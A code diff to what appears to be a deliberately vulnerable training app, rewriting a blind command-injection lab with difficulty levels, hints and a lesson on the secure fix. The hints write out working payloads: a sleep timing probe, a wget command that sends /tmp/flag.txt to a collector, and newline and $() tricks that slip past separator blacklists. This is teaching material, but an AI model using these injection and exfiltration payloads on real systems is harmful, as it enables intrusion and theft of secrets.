@@ -362,14 +362,22 @@ export const LABS = [
     id: 17,
     module: 'cmdi',
     title: 'Blind Command Injection',
-    description: 'Execute commands without visible output',
+    description: 'Exfiltrate a secret you cannot see, out-of-band',
     difficulty: 'hard',
-    points: 40,
+    points: 30,
     security: {
-      low: { label: 'No output filtering', protections: [] },
-      medium: { label: 'Timeout + limited output', protections: ['timeout'] },
-      high: { label: 'Sandbox + no shell', protections: ['sandbox', 'no_shell'] },
+      low: { label: 'Blind, no filter', protections: [] },
+      medium: { label: 'Strips ; and &', protections: ['blacklist'] },
+      high: { label: 'Strips ; & | newline', protections: ['blacklist'] },
+      impossible: { label: 'No shell (execFile argv)', protections: ['no_shell'] },
     },
+    hints: [
+      'Pulsecheck runs nslookup on a host by shelling out, but NEVER shows the output — this is BLIND. POST /api/monitor {host} returns only timing. Confirm you can inject with a delay: host = 127.0.0.1; sleep 5 makes the response take ~5s. The flag is /tmp/flag.txt (see /robots.txt). To read it, exfiltrate out-of-band: an injected wget sends it to the in-lab collector GET /collect?d=…, and the Beacon monitor shows it. The host is a JSON body, so type raw shell characters.',
+      'On low, chain a beacon: host = 127.0.0.1; wget -qO- http://127.0.0.1:3000/collect?d=$(cat /tmp/flag.txt) — the flag lands in the Beacon monitor. On medium ; and & are stripped, so chain with a NEWLINE (Shift+Enter) before the wget line.',
+      'On high ; & | and newlines are all stripped (every separator), but command substitution still runs a command: 127.0.0.1$(wget -qO- http://127.0.0.1:3000/collect?d=$(cat /tmp/flag.txt)) — wget fires as a side effect. Impossible uses execFile(\'nslookup\',[host]) with NO shell, so nothing is interpreted: no delay, no beacon.',
+    ],
+    impossible:
+      'The secure build runs execFile(\'nslookup\', [host]) — the program and its arguments are passed directly as an argv array with NO shell, so ;, |, newlines, and $() are literal characters in the hostname and never interpreted. There is no timing delay and no beacon. Lesson: blindness changes how you DETECT and EXPLOIT command injection (timing + out-of-band exfiltration) but not how you FIX it — remove the shell (execFile/spawn with an argv array) and validate the host against a strict allowlist. Denylisting separators always leaks (substitution, backticks, the next separator you forgot).',
   },
 
   // SSRF
